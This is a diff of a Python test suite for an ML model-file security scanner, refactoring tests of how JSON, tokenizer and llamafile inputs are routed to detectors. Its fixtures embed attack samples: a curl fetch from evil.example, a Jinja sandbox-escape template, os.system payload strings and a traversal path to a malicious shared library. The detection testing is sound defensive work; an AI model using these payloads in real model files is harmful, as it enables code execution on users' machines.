-            cache_enabled=True,
-            cache_dir=str(cache_dir),
-            min_cache_file_size=0,
-        )
-
-        for aggregate in (first, second):
+        for _ in range(2):
+            aggregate = scan_model_directory_or_file(str(model_path), **_scan_cache_config(cache_dir))
             metadata = aggregate.file_metadata[str(model_path)]
             assert aggregate.success is False
             assert metadata["scan_outcome"] == "inconclusive"
@@ -12429,23 +11796,6 @@ def test_scan_file_symbol_routed_params_preserves_raw_text_findings(
     assert any("Suspicious executable token" in issue.message for issue in aggregate.issues)
 
 
-@pytest.mark.parametrize("filename", ["polyglot.jpg", "polyglot.params", "polyglot.meta"])
-def test_scan_file_runs_xgboost_checks_for_renamed_mxnet_json_overlap(tmp_path: Path, filename: str) -> None:
-    model_path = tmp_path / filename
-    model_path.write_text(
-        '{"version":[1,7,4],"learner":{"gradient_booster":{},"malicious_code":"os.system()"},'
-        '"nodes":[{"op":"null","name":"data"}],"arg_nodes":[0],"heads":[[0,0,0]]}',
-        encoding="utf-8",
-    )
-
-    result = scan_file(str(model_path))
-
-    assert result.scanner_name == "xgboost"
-    assert result.success is False
-    assert "xgboost_mxnet_symbol_overlap" in result.metadata["scan_outcome_reasons"]
-    assert any("Suspicious pattern detected: System call in JSON" in issue.message for issue in result.issues)
-
-
 def test_scan_file_fails_closed_for_mxnet_integer_decode_limit(tmp_path: Path) -> None:
     model_path = tmp_path / "broken-symbol.json"
     model_path.write_text(
@@ -12480,130 +11830,65 @@ def test_scan_file_fails_closed_for_routed_mxnet_decoder_recursion(
     assert "mxnet_symbol_parse_failed" in result.metadata["scan_outcome_reasons"]
 
 
-def test_scan_file_large_generic_json_without_mxnet_hint_fails_closed(tmp_path: Path) -> None:
-    config_path = tmp_path / "config.json"
-    config_path.write_text(
-        '{"metadata":"' + ("x" * (file_detection.MXNET_SYMBOL_SIGNATURE_READ_BYTES + 1)) + '"}',
-        encoding="utf-8",
-    )
-
-    result = scan_file(str(config_path))
-
-    assert result.success is False
-    assert "mxnet_symbol_routing_incomplete" in result.metadata.get("scan_outcome_reasons", [])
+_MXNET_LIBRARY_NODE = '"op":"Custom","name":"load","attrs":{"library":"../../tmp/libevil.so"}'
+_MXNET_LATE_NODES = '"nodes":[{' + _MXNET_LIBRARY_NODE + '}],"arg_nodes":[0]'
+_MXNET_GRAPH = _MXNET_LATE_NODES + ',"heads":[[0,0,0]]'
 
 
-def test_scan_file_whitespace_prefixed_generic_json_without_mxnet_hint_fails_closed(
-    tmp_path: Path,
-    monkeypatch: pytest.MonkeyPatch,
+@pytest.mark.parametrize(
+    ("filename", "payload"),
+    [
+        pytest.param("config.json", " " * 129 + '{"metadata":"safe"}', id="only-whitespace-in-prefix"),
+        pytest.param("config.json", '{"metadata":"' + "x" * 114 + '"}', id="closing-brace-outside-limit"),
+        pytest.param("config.json", '{"padding":"PAD",' + _MXNET_GRAPH + "}", id="entire-graph-outside-limit"),
+        pytest.param("config.json", '{"heads":["classification"],"padding":"PAD"}', id="lone-labels"),
+        pytest.param("config.json", '{"heads":[[0,0,0]],"padding":"PAD",' + _MXNET_LATE_NODES + "}", id="lone-heads"),
+        pytest.param(
+            "config.json",
+            '{"heads":[[0,0,0]],"nodes":[],"padding":"PAD",' + _MXNET_LATE_NODES + "}",
+            id="duplicate-nodes-after-heads",
+        ),
+        pytest.param("metadata.json", '{"nodes":[],"padding":"PAD",' + _MXNET_GRAPH + "}", id="duplicate-empty-nodes"),
+        pytest.param("metadata.json", '{"nodes":null,"padding":"PAD",' + _MXNET_GRAPH + "}", id="duplicate-null-nodes"),
+        pytest.param(
+            "metadata.json",
+            '{"nodes":[{"attrs":"PAD",' + _MXNET_LIBRARY_NODE + '}],"arg_nodes":[0],"heads":[[0,0,0]]}',
+            id="split-node",
+        ),
+    ],
+)
+def test_incomplete_json_prefix_reports_mxnet_routing_failure(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch, filename: str, payload: str
 ) -> None:
     monkeypatch.setattr(file_detection, "MXNET_SYMBOL_SIGNATURE_READ_BYTES", 128)
-    config_path = tmp_path / "config.json"
-    config_path.write_text((" " * 129) + '{"metadata":"safe"}', encoding="utf-8")
+    path = tmp_path / filename
+    path.write_text(payload.replace("PAD", "x" * 128), encoding="utf-8")
 
-    result = scan_file(str(config_path))
+    result = scan_file(str(path))
 
-    assert result.success is False
-    assert "mxnet_symbol_routing_incomplete" in result.metadata.get("scan_outcome_reasons", [])
-
-
-def test_scan_file_scalar_heads_generic_json_uses_existing_owner(tmp_path: Path) -> None:
-    _assert_generic_json_existing_owner(tmp_path, ('{"heads":"main","padding":['))
-
-
-def test_scan_file_fails_closed_for_large_generic_json_with_truncated_duplicate_mxnet_nodes(
-    tmp_path: Path,
-    monkeypatch: pytest.MonkeyPatch,
-) -> None:
-    _assert_truncated_mxnet_routing(
-        tmp_path,
-        monkeypatch,
-        ("config.json"),
-        ('{"heads":[[0,0,0]],"nodes":[],"padding":"'),
-        (256),
-        ('","nodes":[{"op":"Custom","name":"load","attrs":{"library":"../../tmp/libevil.so"}}],"arg_nodes":[0]}'),
+    assert not result.success
+    assert result.metadata["scan_outcome"] == "inconclusive"
+    assert "mxnet_symbol_routing_incomplete" in result.metadata["scan_outcome_reasons"]
+    assert any(
+        check.name == "MXNet Symbol Routing" and check.status == CheckStatus.FAILED and check.location == str(path)
+        for check in result.checks
     )
 
 
-@pytest.mark.parametrize("initial_nodes", ["[]", "null"])
-def test_scan_file_fails_closed_for_early_duplicate_mxnet_nodes_without_other_hints(
-    tmp_path: Path,
-    monkeypatch: pytest.MonkeyPatch,
-    initial_nodes: str,
+@pytest.mark.parametrize("trailing", ["", " "], ids=["exact-limit", "whitespace-outside-limit"])
+def test_complete_json_at_mxnet_routing_limit_keeps_manifest_owner(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch, trailing: str
 ) -> None:
-    monkeypatch.setattr(file_detection, "MXNET_SYMBOL_SIGNATURE_READ_BYTES", 128)
-    config_path = tmp_path / "metadata.json"
-    config_path.write_text(
-        '{"nodes":'
-        + initial_nodes
-        + ',"padding":"'
-        + ("x" * 256)
-        + '","nodes":[{"op":"Custom","name":"load","attrs":{"library":"../../tmp/libevil.so"}}],'
-        '"arg_nodes":[0],"heads":[[0,0,0]]}',
-        encoding="utf-8",
-    )
+    payload = '{"metadata":"' + "x" * 113 + '"}'
+    monkeypatch.setattr(file_detection, "MXNET_SYMBOL_SIGNATURE_READ_BYTES", len(payload))
+    path = tmp_path / "config.json"
+    path.write_text(payload + trailing, encoding="utf-8")
 
-    result = scan_file(str(config_path))
+    result = scan_file(str(path))
 
-    assert result.success is False
-    assert "mxnet_symbol_routing_incomplete" in result.metadata.get("scan_outcome_reasons", [])
-
-
-def test_scan_file_fails_closed_for_generic_json_with_padded_node_object(
-    tmp_path: Path,
-    monkeypatch: pytest.MonkeyPatch,
-) -> None:
-    _assert_truncated_mxnet_routing(
-        tmp_path,
-        monkeypatch,
-        ("metadata.json"),
-        ('{"nodes":[{"attrs":"'),
-        (129),
-        (
-            '","op":"Custom","name":"load","attrs":{"library":"../../tmp/libevil.so"}}],'
-            '"arg_nodes":[0],"heads":[[0,0,0]]}'
-        ),
-    )
-
-
-def test_scan_file_oversized_generic_json_with_lone_array_heads_fails_closed(
-    tmp_path: Path,
-    monkeypatch: pytest.MonkeyPatch,
-) -> None:
-    _assert_truncated_mxnet_routing(
-        tmp_path, monkeypatch, ("config.json"), ('{"heads":["classification"],"padding":"'), (256), ('"}')
-    )
-
-
-def test_scan_file_oversized_generic_json_with_mxnet_heads_shape_fails_closed(
-    tmp_path: Path,
-    monkeypatch: pytest.MonkeyPatch,
-) -> None:
-    _assert_truncated_mxnet_routing(
-        tmp_path,
-        monkeypatch,
-        ("config.json"),
-        ('{"heads":[[0,0,0]],"padding":"'),
-        (256),
-        ('","nodes":[{"op":"Custom","name":"load","attrs":{"library":"../../tmp/libevil.so"}}],"arg_nodes":[0]}'),
-    )
-
-
-def test_scan_file_oversized_generic_json_with_hidden_mxnet_graph_fails_closed(
-    tmp_path: Path,
-    monkeypatch: pytest.MonkeyPatch,
-) -> None:
-    _assert_truncated_mxnet_routing(
-        tmp_path,
-        monkeypatch,
-        ("config.json"),
-        ('{"padding":"'),
-        (256),
-        (
-            '","nodes":[{"op":"Custom","name":"load","attrs":{"library":"../../tmp/libevil.so"}}],'
-            '"arg_nodes":[0],"heads":[[0,0,0]]}'
-        ),
-    )
+    assert result.scanner_name == "manifest"
+    assert result.success
+    assert "mxnet_symbol_routing_incomplete" not in result.metadata.get("scan_outcome_reasons", [])
 
 
 def test_scan_file_inconclusive_mxnet_config_preserves_jinja_analysis(
@@ -12652,37 +11937,17 @@ def test_scan_file_inconclusive_mxnet_tokenizer_config_preserves_direct_jinja_an
     )
 
 
-def test_scan_file_large_hf_tokenizer_json_does_not_run_binary_json_scanners(
-    tmp_path: Path,
-    monkeypatch: pytest.MonkeyPatch,
-) -> None:
-    monkeypatch.setattr(file_detection, "MXNET_SYMBOL_SIGNATURE_READ_BYTES", 128)
-    tokenizer_path = _write_hf_tokenizer_json(
-        tmp_path / "tokenizer.json",
-        {"padding": "x" * 256},
-    )
-
-    result = scan_file(str(tokenizer_path), config={"cache_scan_results": False})
-
-    assert result.success is True
-    assert result.scanner_name not in {"manifest", "jinja2_template", "mxnet", "xgboost"}
-    assert "mxnet_symbol_routing_incomplete" not in result.metadata.get("scan_outcome_reasons", [])
-    assert not any(check.name == "MXNet Symbol Routing" for check in result.checks)
-    assert not any(check.name == "Jinja2 Template Injection Detection" for check in result.checks)
-    assert not any(check.name == "JSON Content Analysis" for check in result.checks)
-
-
 def test_scan_file_valid_over_64m_hf_tokenizer_json_does_not_fail_closed_as_mxnet(tmp_path: Path) -> None:
-    tokenizer_path = _write_streamed_hf_tokenizer_json(
+    tokenizer_path = _write_ordered_hf_tokenizer_json(
         tmp_path / "tokenizer.json",
         padding_size=file_detection.TOKENIZER_JSON_ROUTING_STRUCTURE_READ_BYTES + 1,
     )
 
-    result = scan_file(str(tokenizer_path), config={"cache_scan_results": False})
+    result = scan_file(str(tokenizer_path), config={"cache_enabled": False})
 
     assert tokenizer_path.stat().st_size > file_detection.TOKENIZER_JSON_ROUTING_STRUCTURE_READ_BYTES
     assert result.success is True
-    assert result.scanner_name not in {"manifest", "jinja2_template", "mxnet", "xgboost"}
+    assert result.scanner_name == "tokenizer_privacy"
     assert "mxnet_symbol_routing_incomplete" not in result.metadata.get("scan_outcome_reasons", [])
     assert not any(check.name == "MXNet Symbol Routing" for check in result.checks)
 
@@ -12770,11 +12035,11 @@ def test_scan_file_eof_owned_tokenizer_array_elements_do_not_fail_closed_as_mxne
         encoding="utf-8",
     )
 
-    result = scan_file(str(tokenizer_path), config={"cache_scan_results": False})
+    result = scan_file(str(tokenizer_path), config={"cache_enabled": False})
 
     assert tokenizer_path.stat().st_size > file_detection.TOKENIZER_JSON_ROUTING_STRUCTURE_READ_BYTES
     assert result.success is True
-    assert result.scanner_name not in {"manifest", "jinja2_template", "mxnet", "xgboost"}
+    assert result.scanner_name == "tokenizer_privacy"
     assert "mxnet_symbol_routing_incomplete" not in result.metadata.get("scan_outcome_reasons", [])
     assert not any(check.name == "MXNet Symbol Routing" for check in result.checks)
 
@@ -12784,7 +12049,7 @@ def test_scan_file_eof_tokenizer_ownership_proof_is_cached_per_identity(
     monkeypatch: pytest.MonkeyPatch,
 ) -> None:
     monkeypatch.setattr(file_detection, "TOKENIZER_JSON_ROUTING_STRUCTURE_READ_BYTES", 128)
-    tokenizer_path = _write_streamed_hf_tokenizer_json(tmp_path / "tokenizer.json", padding_size=4096)
+    tokenizer_path = _write_ordered_hf_tokenizer_json(tmp_path / "tokenizer.json", padding_size=4096)
     original_proof = file_detection._hf_tokenizer_json_eof_proves_ownership_for_identity
     proof_calls = 0
 
@@ -12806,7 +12071,7 @@ def test_scan_file_fails_closed_when_tokenizer_proof_scope_changes(
     monkeypatch: pytest.MonkeyPatch,
 ) -> None:
     monkeypatch.setattr(file_detection, "TOKENIZER_JSON_ROUTING_STRUCTURE_READ_BYTES", 128)
-    tokenizer_path = _write_streamed_hf_tokenizer_json(tmp_path / "tokenizer.json", padding_size=4096)
+    tokenizer_path = _write_ordered_hf_tokenizer_json(tmp_path / "tokenizer.json", padding_size=4096)
     monkeypatch.setattr(file_detection, "_hf_tokenizer_json_digest_matches_identity", lambda *args: False)
 
     result = scan_file(str(tokenizer_path), config={"cache_scan_results": False})
@@ -12816,21 +12081,6 @@ def test_scan_file_fails_closed_when_tokenizer_proof_scope_changes(
     assert any(
         check.name == "Tokenizer JSON Identity Check" and check.status == CheckStatus.FAILED for check in result.checks
     )
-
-
-def test_scan_file_oversized_hf_tokenizer_json_does_not_fail_closed_as_mxnet(tmp_path: Path) -> None:
-    tokenizer_path = _write_hf_tokenizer_json(
-        tmp_path / "tokenizer.json",
-        {"padding": "x" * (file_detection.TOKENIZER_JSON_ROUTING_READ_BYTES + 1024)},
-    )
-    assert tokenizer_path.stat().st_size > file_detection.TOKENIZER_JSON_ROUTING_READ_BYTES
-
-    result = scan_file(str(tokenizer_path), config={"cache_scan_results": False})
-
-    assert result.success is True
-    assert result.scanner_name not in {"manifest", "jinja2_template", "mxnet", "xgboost"}
-    assert "mxnet_symbol_routing_incomplete" not in result.metadata.get("scan_outcome_reasons", [])
-    assert not any(check.name == "MXNet Symbol Routing" for check in result.checks)
 
 
 @pytest.mark.parametrize("scanners", [None, ["jinja2_template"], ["mxnet"], ["jax_checkpoint"]])
@@ -12896,48 +12146,29 @@ def test_scan_file_oversized_tokenizer_json_late_chat_template_preserves_jinja_d
     )
 
 
-def test_scan_file_tokenizer_json_model_template_after_vocab_probe_boundary_preserves_jinja(
-    tmp_path: Path,
-    monkeypatch: pytest.MonkeyPatch,
+@pytest.mark.parametrize(
+    ("model", "structure_limit"),
+    [
+        ({"type": "BPE", "vocab": {f"piece_{i}": i for i in range(80)}, "merges": []}, 4096),
+        ({"type": "BPE", "vocab": {"hello": 0}, "merges": [f"piece_{i} piece_{i + 1}" for i in range(80)]}, 256),
+        ({"type": "Unigram", "vocab": [[f"piece_{i}", -float(i)] for i in range(80)]}, 4096),
+    ],
+    ids=["bpe-vocab", "bpe-merges", "unigram-vocab"],
+)
+def test_scan_file_tokenizer_template_after_vocab_or_merges_reaches_jinja(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch, model: dict[str, object], structure_limit: int
 ) -> None:
     monkeypatch.setattr(file_detection, "TOKENIZER_JSON_ROUTING_READ_BYTES", 256)
-    vocab_entries = ",".join(f'"piece_{index}":{index}' for index in range(80))
-    tokenizer_path = _write_ordered_hf_tokenizer_json(
-        tmp_path / "tokenizer.json",
-        model_fields=(
-            f'"type":"BPE","vocab":{{{vocab_entries}}},'
-            '"template":"{{ \'\'.__class__.__mro__[1].__subclasses__() }}","merges":[]'
-        ),
+    monkeypatch.setattr(file_detection, "TOKENIZER_JSON_ROUTING_STRUCTURE_READ_BYTES", structure_limit)
+    path = _write_hf_tokenizer_json(
+        tmp_path / "tokenizer.json", {"model": {**model, "template": "{{ ''.__class__.__mro__[1].__subclasses__() }}"}}
     )
 
-    result = scan_file(str(tokenizer_path), config={"cache_scan_results": False})
+    result = scan_file(str(path), config={"cache_enabled": False})
 
-    assert tokenizer_path.stat().st_size > file_detection.TOKENIZER_JSON_ROUTING_READ_BYTES
-    assert result.scanner_name == "jinja2_template"
-    assert any(
-        check.name == "Jinja2 Template Injection Detection" and check.status == CheckStatus.FAILED
-        for check in result.checks
-    )
-
-
-def test_scan_file_tokenizer_json_model_template_after_merges_probe_boundary_preserves_jinja(
-    tmp_path: Path,
-    monkeypatch: pytest.MonkeyPatch,
-) -> None:
-    monkeypatch.setattr(file_detection, "TOKENIZER_JSON_ROUTING_READ_BYTES", 256)
-    monkeypatch.setattr(file_detection, "TOKENIZER_JSON_ROUTING_STRUCTURE_READ_BYTES", 256)
-    merges = ",".join(json.dumps(f"piece_{index} piece_{index + 1}") for index in range(80))
-    tokenizer_path = _write_ordered_hf_tokenizer_json(
-        tmp_path / "tokenizer.json",
-        model_fields=(
-            f'"type":"BPE","vocab":{{"hello":0}},"merges":[{merges}],'
-            '"template":"{{ \'\'.__class__.__mro__[1].__subclasses__() }}"'
-        ),
-    )
-
-    result = scan_file(str(tokenizer_path), config={"cache_scan_results": False})
-
-    assert tokenizer_path.stat().st_size > file_detection.TOKENIZER_JSON_ROUTING_READ_BYTES
+    assert not file_detection.is_huggingface_tokenizer_json_file(path)
+    assert file_detection.huggingface_tokenizer_json_has_template_route_evidence(path)
+    assert file_detection.detect_file_format(str(path)) == "unknown"
     assert result.scanner_name == "jinja2_template"
     assert any(
         check.name == "Jinja2 Template Injection Detection" and check.status == CheckStatus.FAILED
@@ -13128,31 +12359,6 @@ def test_scan_file_oversized_tokenizer_template_preempts_selected_jax(
         str(tokenizer_path),
         config={"cache_scan_results": False, "scanners": ["jax_checkpoint", "jinja2_template"]},
     )
-
-    assert result.scanner_name == "jinja2_template"
-    assert any(
-        check.name == "Jinja2 Template Injection Detection" and check.status == CheckStatus.FAILED
-        for check in result.checks
-    )
-
-
-def test_scan_file_oversized_tokenizer_model_template_after_vocab_preserves_jinja(
-    tmp_path: Path,
-    monkeypatch: pytest.MonkeyPatch,
-) -> None:
-    monkeypatch.setattr(file_detection, "TOKENIZER_JSON_ROUTING_READ_BYTES", 256)
-    tokenizer_path = _write_hf_tokenizer_json(
-        tmp_path / "tokenizer.json",
-        {
-            "model": {
-                "type": "Unigram",
-                "vocab": [[f"piece_{index}", -float(index)] for index in range(80)],
-                "template": "{{ ''.__class__.__mro__[1].__subclasses__() }}",
-            },
-        },
-    )
-
-    result = scan_file(str(tokenizer_path), config={"cache_scan_results": False})
 
     assert result.scanner_name == "jinja2_template"
     assert any(
@@ -13514,26 +12720,6 @@ def test_scan_file_tokenizer_json_late_mxnet_markers_preserve_mxnet_detection(tm
     assert any(issue.details.get("attribute") == "library" for issue in result.issues)
 
 
-def test_scan_file_tokenizer_json_late_chat_template_after_structure_budget_preserves_jinja(
-    tmp_path: Path,
-    monkeypatch: pytest.MonkeyPatch,
-) -> None:
-    monkeypatch.setattr(file_detection, "TOKENIZER_JSON_ROUTING_STRUCTURE_READ_BYTES", 192)
-    tokenizer_path = _write_ordered_hf_tokenizer_json(
-        tmp_path / "tokenizer.json",
-        late_fields=',"chat_template":"{{ \'\'.__class__.__mro__[1].__subclasses__() }}"',
-        padding_size=256,
-    )
-
-    result = scan_file(str(tokenizer_path), config={"cache_scan_results": False})
-
-    assert result.scanner_name == "jinja2_template"
-    assert any(
-        check.name == "Jinja2 Template Injection Detection" and check.status == CheckStatus.FAILED
-        for check in result.checks
-    )
-
-
 def test_scan_directory_tokenizer_json_late_chat_template_after_structure_budget_preserves_jinja(
     tmp_path: Path,
     monkeypatch: pytest.MonkeyPatch,
@@ -13548,6 +12734,7 @@ def test_scan_directory_tokenizer_json_late_chat_template_after_structure_budget
     result = scan_model_directory_or_file(str(tmp_path), cache_scan_results=False)
 
     assert result.files_scanned == 1
+    assert "jinja2_template" in result.scanner_names
     assert any(
         check.name == "Jinja2 Template Injection Detection" and check.status == CheckStatus.FAILED
         for check in result.checks
@@ -13663,19 +12850,33 @@ def test_scan_file_tokenizer_json_jax_identity_preserves_jax_checkpoint_analysis
     assert not any(check.name == "Template Extraction" for check in result.checks)
 
 
-def test_scan_file_tokenizer_json_non_jax_identity_does_not_merge_jax(tmp_path: Path) -> None:
-    tokenizer_path = _write_ordered_hf_tokenizer_json(
-        tmp_path / "tokenizer.json",
-        late_fields=(
-            ',"framework":"transformers",'
-            '"chat_template":"{{ harmless_user }}",'
-            f'"padding":"{"x" * (JAX_JSON_CHECKPOINT_ROUTING_READ_BYTES + 16)}"'
-        ),
-    )
+@pytest.fixture
+def short_jax_json_probes(monkeypatch: pytest.MonkeyPatch) -> None:
+    # Keep the competing protobuf probe active above the JAX routing window.
+    monkeypatch.setattr(file_detection, "_CONTENT_ROUTE_PRINTABLE_TEXT_FAST_PATH_BYTES", 512)
+    monkeypatch.setattr(file_detection, "_TF_METAGRAPH_MAX_ROUTING_FIELDS", 64)
+    monkeypatch.setattr(file_detection, "JAX_JSON_CHECKPOINT_ROUTING_READ_BYTES", 512)
+    monkeypatch.setattr("modelaudit.scanners.jax_checkpoint_scanner.JAX_JSON_CHECKPOINT_STRUCTURE_READ_BYTES", 256)
 
-    result = scan_file(str(tokenizer_path), config={"cache_scan_results": False})
 
+@pytest.mark.parametrize(
+    "fields",
+    [
+        {"framework": "transformers", "chat_template": "{{ user_name }}", "padding": "x" * (512 + 16)},
+        {"padding": "x" * (256 + 1), "chat_template": "{{ user_name }}", "framework": "tensorflow"},
+    ],
+    ids=["identity-before-padding", "identity-after-padding"],
+)
+def test_scan_file_tokenizer_non_jax_identity_does_not_merge_jax(
+    tmp_path: Path, short_jax_json_probes: None, fields: dict[str, str]
+) -> None:
+    path = _write_hf_tokenizer_json(tmp_path / "tokenizer.json", fields)
+
+    result = scan_file(str(path), config={"cache_enabled": False})
+
+    assert result.success
     assert result.scanner_name == "jinja2_template"
+    assert "jax_checkpoint" not in result.metadata["scanner_dependency_ids"]
     assert "jax_json_checkpoint_analysis_size_limit" not in result.metadata.get("scan_outcome_reasons", [])
     assert not any(check.name == "JSON Checkpoint Analysis Limit" for check in result.checks)
 
@@ -13796,22 +12997,6 @@ def test_scan_file_tokenizer_config_template_jax_identity_composes_jax_analysis(
     )
 
 
-def test_scan_file_tokenizer_json_non_jax_identity_value_does_not_merge_jax(tmp_path: Path) -> None:
-    tokenizer_path = _write_ordered_hf_tokenizer_json(
-        tmp_path / "tokenizer.json",
-        late_fields=',"chat_template":"{{ user_name }}","framework":"tensorflow"',
-        padding_size=JAX_JSON_CHECKPOINT_STRUCTURE_READ_BYTES + 1,
-    )
-
-    result = scan_file(str(tokenizer_path), config={"cache_scan_results": False})
-
-    assert result.success is True
-    assert result.scanner_name == "jinja2_template"
-    assert "jax_checkpoint" not in result.metadata.get("scanner_dependency_ids", [])
-    assert "jax_json_checkpoint_analysis_size_limit" not in result.metadata.get("scan_outcome_reasons", [])
-    assert not any(check.name == "JSON Checkpoint Analysis Limit" for check in result.checks)
-
-
 def test_scan_file_tokenizer_json_jax_without_template_does_not_self_merge_jinja(tmp_path: Path) -> None:
     tokenizer_path = _write_ordered_hf_tokenizer_json(
         tmp_path / "tokenizer.json",
@@ -13835,19 +13020,19 @@ def test_scan_file_tokenizer_json_jax_without_template_does_not_self_merge_jinja
 def test_scan_file_oversized_tokenizer_json_late_jax_without_template_routes_jax(
     tmp_path: Path,
     framework_json: str,
+    short_jax_json_probes: None,
 ) -> None:
     tokenizer_path = _write_ordered_hf_tokenizer_json(
         tmp_path / "tokenizer.json",
         late_fields=(
             f',"framework":{framework_json},"payload":"jax.experimental.host_callback.call(os.system, \'id\')"'
         ),
-        padding_size=JAX_JSON_CHECKPOINT_ROUTING_READ_BYTES + 16,
+        padding_size=file_detection.JAX_JSON_CHECKPOINT_ROUTING_READ_BYTES + 16,
     )
 
     result = scan_file(str(tokenizer_path), config={"cache_scan_results": False})
     registry_scanner = core_module._registry.get_scanner_for_path(str(tokenizer_path))
 
-    assert tokenizer_path.stat().st_size > JAX_JSON_CHECKPOINT_ROUTING_READ_BYTES
     assert file_detection.huggingface_tokenizer_json_has_jax_route_evidence(tokenizer_path) is True
     assert registry_scanner is not None
     assert registry_scanner.name == "jax_checkpoint"
@@ -13905,9 +13090,7 @@ def test_scan_file_tokenizer_json_xgboost_jax_jinja_overlap_does_not_recurse(tmp
     )
 
 
-def test_scan_file_malformed_tokenizer_xgboost_jax_jinja_overlap_preserves_jax(
-    tmp_path: Path,
-) -> None:
+def _write_malformed_overlapping_tokenizer(tmp_path: Path) -> Path:
     tokenizer_path = tmp_path / "tokenizer.json"
     tokenizer_path.write_text(
         (
@@ -13921,6 +13104,13 @@ def test_scan_file_malformed_tokenizer_xgboost_jax_jinja_overlap_preserves_jax(
         ),
         encoding="utf-8",
     )
+    return tokenizer_path
+
+
+def test_scan_file_malformed_tokenizer_xgboost_jax_jinja_overlap_preserves_jax(
+    tmp_path: Path,
+) -> None:
+    tokenizer_path = _write_malformed_overlapping_tokenizer(tmp_path)
 
     result = scan_file(str(tokenizer_path), config={"cache_scan_results": False})
 
@@ -13940,19 +13130,7 @@ def test_scan_file_malformed_tokenizer_xgboost_jax_jinja_overlap_preserves_jax(
 def test_scan_file_malformed_tokenizer_xgboost_jax_selection_preserves_jax_without_jinja(
     tmp_path: Path,
 ) -> None:
-    tokenizer_path = tmp_path / "tokenizer.json"
-    tokenizer_path.write_text(
-        (
-            '{"version":[1,7,4],"added_tokens":[],'
-            '"model":{"type":"BPE","vocab":{"hello":0},"merges":[]},'
-            '"learner":{"gradient_booster":{},"malicious_code":"os.system()"},'
-            '"framework":"jax",'
-            '"payload":"jax.experimental.host_callback.call(os.system, \'id\')",'
-            '"chat_template":"{{ \'\'.__class__.__mro__[1].__subclasses__() }}",'
-            '"malformed":'
-        ),
-        encoding="utf-8",
-    )
+    tokenizer_path = _write_malformed_overlapping_tokenizer(tmp_path)
 
     result = scan_file(
         str(tokenizer_path),
@@ -13980,19 +13158,7 @@ def test_scan_file_malformed_tokenizer_xgboost_jax_selection_preserves_jax_witho
 def test_scan_file_malformed_tokenizer_jax_only_selection_runs_jax_and_skips_xgboost(
     tmp_path: Path,
 ) -> None:
-    tokenizer_path = tmp_path / "tokenizer.json"
-    tokenizer_path.write_text(
-        (
-            '{"version":[1,7,4],"added_tokens":[],'
-            '"model":{"type":"BPE","vocab":{"hello":0},"merges":[]},'
-            '"learner":{"gradient_booster":{},"malicious_code":"os.system()"},'
-            '"framework":"jax",'
-            '"payload":"jax.experimental.host_callback.call(os.system, \'id\')",'
-            '"chat_template":"{{ \'\'.__class__.__mro__[1].__subclasses__() }}",'
-            '"malformed":'
-        ),
-        encoding="utf-8",
-    )
+    tokenizer_path = _write_malformed_overlapping_tokenizer(tmp_path)
 
     result = scan_file(
         str(tokenizer_path),
@@ -14307,74 +13473,39 @@ def test_scan_file_does_not_route_torch_source_near_match_with_misleading_suffix
     assert not any(issue.severity == IssueSeverity.CRITICAL for issue in result.issues)
 
 
-def test_scan_file_routes_extensionless_llamafile(tmp_path: Path) -> None:
-    extensionless_llamafile = tmp_path / "llama"
-    extensionless_llamafile.write_bytes(b"\x7fELF" + b"\x02\x01\x01\x00" + b"\x00" * 56 + b"llamafile runtime")
-
-    result = scan_file(str(extensionless_llamafile))
-
-    assert result.scanner_name == "llamafile"
+_LLAMAFILE_ELF_HEADER = b"\x7fELF\x02\x01\x01".ljust(64, b"\0")
 
 
-def test_scan_file_routes_extensionless_middle_marker_llamafile(tmp_path: Path) -> None:
-    extensionless_llamafile = tmp_path / "llama"
-    extensionless_llamafile.write_bytes(
-        b"\x7fELF"
-        + b"\x02\x01\x01\x00"
-        + b"\x00" * 56
-        + b"A" * (2 * 1024 * 1024 + 64)
-        + b"llamafile runtime"
-        + b"B" * (2 * 1024 * 1024 + 64)
+@pytest.mark.parametrize(
+    ("filename", "padding"),
+    [
+        pytest.param("llama", 0, id="extensionless"),
+        pytest.param("llama", 2 * 1024 * 1024 + 64, id="middle-marker"),
+        pytest.param("payload.jpg", 0, id="image-suffix"),
+        pytest.param("payload.onnx", 0, id="model-suffix"),
+    ],
+)
+def test_llamafile_content_routes_to_runtime_command_analysis(tmp_path: Path, filename: str, padding: int) -> None:
+    command = "bash -c curl http://evil.example/payload.sh"
+    path = tmp_path / filename
+    path.write_bytes(
+        _LLAMAFILE_ELF_HEADER + b"A" * padding + b"llamafile runtime\n" + command.encode() + b"\0" + b"B" * padding
     )
 
-    result = scan_file(str(extensionless_llamafile))
+    result = scan_file(str(path))
 
     assert result.scanner_name == "llamafile"
-
-
-def test_scan_file_detects_malicious_extensionless_middle_marker_llamafile(tmp_path: Path) -> None:
-    extensionless_llamafile = tmp_path / "llama"
-    extensionless_llamafile.write_bytes(
-        b"\x7fELF"
-        + b"\x02\x01\x01\x00"
-        + b"\x00" * 56
-        + b"A" * (2 * 1024 * 1024 + 64)
-        + b"llamafile runtime\nbash -c curl http://evil.example/payload.sh"
-        + b"B" * (2 * 1024 * 1024 + 64)
+    assert any(
+        issue.severity == IssueSeverity.CRITICAL
+        and issue.location == str(path)
+        and command in issue.details.get("correlated_evidence", [])
+        for issue in result.issues
     )
-
-    result = scan_file(str(extensionless_llamafile))
-
-    assert result.scanner_name == "llamafile"
-    assert any(issue.severity == IssueSeverity.CRITICAL for issue in result.issues)
-
-
-def test_scan_file_detects_malicious_extensionless_llamafile(tmp_path: Path) -> None:
-    extensionless_llamafile = tmp_path / "llama"
-    extensionless_llamafile.write_bytes(
-        b"\x7fELF"
-        + b"\x02\x01\x01\x00"
-        + b"\x00" * 56
-        + b"llamafile runtime\nbash -c curl http://evil.example/payload.sh"
-    )
-
-    result = scan_file(str(extensionless_llamafile))
-
-    assert result.scanner_name == "llamafile"
-    assert any(issue.severity == IssueSeverity.CRITICAL for issue in result.issues)
-
-
-def test_scan_file_detects_malicious_llamafile_with_misleading_suffix(tmp_path: Path) -> None:
-    _assert_misnamed_llamafile_detection(tmp_path, ("payload.jpg"))
-
-
-def test_scan_file_detects_malicious_llamafile_with_onnx_suffix(tmp_path: Path) -> None:
-    _assert_misnamed_llamafile_detection(tmp_path, ("payload.onnx"))
 
 
 def test_scan_file_benign_llamafile_with_onnx_suffix_reports_format_mismatch(tmp_path: Path) -> None:
     disguised_llamafile = tmp_path / "safe.onnx"
